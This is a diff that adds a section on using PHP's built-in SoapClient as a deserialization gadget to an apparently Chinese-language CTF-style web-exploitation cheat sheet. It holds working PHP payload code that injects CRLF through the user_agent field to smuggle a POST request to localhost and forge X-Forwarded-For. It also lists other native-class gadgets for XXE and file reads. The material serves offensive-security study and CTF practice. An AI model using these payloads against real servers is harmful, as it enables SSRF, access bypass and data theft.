@@ -533,6 +533,53 @@ is_file  is_dir  copy  rename  scandir
 
 **非预期入口**：`PDO` 的 pgsql 驱动有 `pgsqlCopyFromFile` 与 `dsn_from_uri` 会走 `phar` 解析，等于把 phar 触发面扩到了数据库连接串。另两条常被漏：`SoapClient` 的 `_user_agent` 属性可注入 CRLF 造 SSRF；`session.upload_progress.enabled=On` 时文件名含 `|` 可接序列化串。
 
+### 6.5b `SoapClient` 原生类当 gadget
+
+`SoapClient` 是 PHP 内置类，**不需要目标代码里有任何自定义类** —— 只要能 `unserialize`，就能直接构造它。它有两个注入位置，都在序列化时可控：
+
+| 属性 | 注入点 | 效果 |
+|---|---|---|
+| `_user_agent` | 原样拼进请求头的 `User-Agent:` 行 | CRLF 走私任意头/请求体 |
+| `_uri` | 拼进 XML 请求体的命名空间 | XML 注入 |
+| `_location` | 请求目标 URL | 决定打哪 |
+
+**构造**（`_user_agent` 走私一个完整 POST）：
+
+```php
+$post = 'x=1';
+$ua = "dotast\r\n"
+    . "Content-Type: application/x-www-form-urlencoded\r\n"
+    . "Content-Length: " . strlen($post) . "\r\n\r\n"
+    . $post;
+
+$a = new SoapClient(null, [
+    'location'   => 'http://127.0.0.1/flag.php',
+    'user_agent' => $ua,
+    'uri'        => 'aaa',
+]);
+echo serialize($a);
+```
+
+**为什么能打内网**：反序列化发生在服务端，`location` 指向 `127.0.0.1` 就是**服务端自己**发起的请求 —— 自带 SSRF，还能绕 `X-Forwarded-For` 之类的本机校验：
+
+```php
+$ua = "x\r\nX-Forwarded-For: 127.0.0.1,127.0.0.1\r\n"
+    . "Content-Type: application/x-www-form-urlencoded\r\n"
+    . "Content-Length: " . strlen($post) . "\r\n\r\n" . $post;
+```
+
+**判据**：`unserialize` 入口存在，且**不需要 gadget 链**就能直接构造 `SoapClient` —— 只要目标环境开了 `soap` 扩展（默认常开）。这是「无 gadget 反序列化」的首选。
+
+**同类原生类 gadget**：
+
+| 类 | 原语 |
+|---|---|
+| `SoapClient` | CRLF 走私 + SSRF |
+| `SimpleXMLElement` | XXE（老版本） |
+| `Error` / `Exception` | `__toString` 触发点，可当链的接续 |
+| `SplFileObject` | 文件读（`__toString` 返回首行） |
+| `DirectoryIterator` | 目录列举（`__toString` 返回文件名） |
+
 ### 6.6 PHP create_function + 反序列化组合
 
 ```php
